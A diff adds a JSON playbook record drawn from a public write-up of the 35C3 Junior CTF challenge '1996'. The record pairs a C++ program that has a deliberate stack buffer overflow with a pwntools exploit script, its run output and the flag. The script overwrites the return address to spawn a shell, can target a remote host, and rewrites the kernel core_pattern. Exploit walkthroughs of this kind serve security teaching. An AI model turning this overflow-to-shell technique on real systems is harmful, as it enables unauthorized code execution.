@@ -1,0 +1,158 @@
+{
+  "id": "dvd848-ctfs-893a4a03223e",
+  "technique_id": "TECH-F896AC699BCDA2D6",
+  "name": "1996",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "2018 35 C 3 Junior",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "It's 1996 all over again! A binary file was attached as well.",
+  "concept": "It's 1996 all over again! A binary file was attached as well.",
+  "objective": "Reproduce the documented solution for 1996 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "0x{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_35C3_Junior/1996.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_35C3_Junior/1996.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:01.148800+00:00",
+    "content_sha256": "2c07d5d9df865667dcd8e335542216a9366bbb5b82f6fc93e504b17217c94f3b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "9f6ce4fe2acefe293d03b008e3332e10da2f446ad2318e86d32d77d841f76f62",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_35C3_Junior/1996.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_35C3_Junior/1996.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:01.148856+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "1996",
+      "buffer_overflow",
+      "2018 35 C 3 Junior"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "It's 1996 all over again! A binary file was attached as well.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// compile with -no-pie -fno-stack-protector\n\n#include \n#include \n#include \n\nusing namespace std;\n\nvoid spawn_shell() {\n    char* args[] = {(char*)\"/bin/bash\", NULL};\n    execve(\"/bin/bash\", args, NULL);\n}\n\nint main() {\n    char buf[1024];\n\n    cout > buf;\n\n    cout << buf << \"=\" << getenv(buf) << endl;\n}",
+      "language": "c++",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "It's pretty simple to notice the buffer overflow - main declares a buffer of 1024 bytes, but does not limit the input read into it. We just need to overflow the buffer, override the return address of main with the address of spawn_shell and we're done. The script: The output: The flag: 35C3_b29a2800780d85cfc346ce5d64f52e59c8d12c14",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nLOCAL_PATH = \"./1996\"\n\ndef get_process(is_remote = False):\n    if is_remote:\n        return remote(\"{target_ip}\", 22227)\n    else:\n        return process(LOCAL_PATH)\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Which environment variable do you want to read? \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(LOCAL_PATH)\n    payload = cyclic(1200, n = 8)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = 8)\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-r\", \"--remote\", help=\"Execute on remote server\", action=\"store_true\")\nargs = parser.parse_args()\n\ne = ELF(LOCAL_PATH)\ncontext.binary = e.path\n\nlog.info(\"Address of spawn_shell(): <REDACTED_FLAG>\".format(e.symbols[\"_Z11spawn_shellv\"]))\noffset = get_overflow_offset()\n\np = get_process(args.remote)\npayload = fit({offset: p64(e.symbols[\"_Z11spawn_shellv\"])})\n\nsend_payload(p, payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/35c3ctf/1996/file# python exploit.py -r\n[*] '/media/sf_CTFs/35c3ctf/1996/file/1996'\n    Arch:     amd64-64-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x400000)\n[*] Address of spawn_shell(): 0x400897\n[+] Starting local process './1996': pid 925\n[*] Process './1996' stopped with exit code -11 (SIGSEGV) (pid 925)\n[+] Parsing corefile...: Done\n[*] '/media/sf_CTFs/35c3ctf/1996/file/core.925'\n    Arch:      amd64-64-little\n    RIP:       0x400967\n    RSP:       0x7ffd70e8a2f8\n    Exe:       '/media/sf_CTFs/35c3ctf/1996/file/1996' (0x400000)\n    Fault:     0x6661616161616167\n[*] Overflow offset: 1048\n[+] Opening connection to {target_ip} on port 22227: Done\n[*] Switching to interactive mode\naaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaazaabbaabcaabdaabeaabfaabgaabhaabiaabjaabkaablaabmaabnaaboaabpaabqaabraabsaabtaabuaabvaabwaabxaabyaabzaacbaaccaa",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "It's 1996 all over again! A binary file was attached as well.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// compile with -no-pie -fno-stack-protector\n\n#include \n#include \n#include \n\nusing namespace std;\n\nvoid spawn_shell() {\n    char* args[] = {(char*)\"/bin/bash\", NULL};\n    execve(\"/bin/bash\", args, NULL);\n}\n\nint main() {\n    char buf[1024];\n\n    cout > buf;\n\n    cout << buf << \"=\" << getenv(buf) << endl;\n}",
+      "language": "c++",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "It's pretty simple to notice the buffer overflow - main declares a buffer of 1024 bytes, but does not limit the input read into it. We just need to overflow the buffer, override the return address of main with the address of spawn_shell and we're done. The script: The output: The flag: 35C3_b29a2800780d85cfc346ce5d64f52e59c8d12c14",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nLOCAL_PATH = \"./1996\"\n\ndef get_process(is_remote = False):\n    if is_remote:\n        return remote(\"{target_ip}\", 22227)\n    else:\n        return process(LOCAL_PATH)\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Which environment variable do you want to read? \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(LOCAL_PATH)\n    payload = cyclic(1200, n = 8)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = 8)\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-r\", \"--remote\", help=\"Execute on remote server\", action=\"store_true\")\nargs = parser.parse_args()\n\ne = ELF(LOCAL_PATH)\ncontext.binary = e.path\n\nlog.info(\"Address of spawn_shell(): <REDACTED_FLAG>\".format(e.symbols[\"_Z11spawn_shellv\"]))\noffset = get_overflow_offset()\n\np = get_process(args.remote)\npayload = fit({offset: p64(e.symbols[\"_Z11spawn_shellv\"])})\n\nsend_payload(p, payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/35c3ctf/1996/file# python exploit.py -r\n[*] '/media/sf_CTFs/35c3ctf/1996/file/1996'\n    Arch:     amd64-64-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x400000)\n[*] Address of spawn_shell(): 0x400897\n[+] Starting local process './1996': pid 925\n[*] Process './1996' stopped with exit code -11 (SIGSEGV) (pid 925)\n[+] Parsing corefile...: Done\n[*] '/media/sf_CTFs/35c3ctf/1996/file/core.925'\n    Arch:      amd64-64-little\n    RIP:       0x400967\n    RSP:       0x7ffd70e8a2f8\n    Exe:       '/media/sf_CTFs/35c3ctf/1996/file/1996' (0x400000)\n    Fault:     0x6661616161616167\n[*] Overflow offset: 1048\n[+] Opening connection to {target_ip} on port 22227: Done\n[*] Switching to interactive mode\naaaabaaacaaadaaaeaaafaaagaaahaaaiaaajaaakaaalaaamaaanaaaoaaapaaaqaaaraaasaaataaauaaavaaawaaaxaaayaaazaabbaabcaabdaabeaabfaabgaabhaabiaabjaabkaablaabmaabnaaboaabpaabqaabraabsaabtaabuaabvaabwaabxaabyaabzaacbaaccaa",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:01.610971+00:00",
+  "updated_at": "2026-11-26T13:53:01.610989+00:00"
+}
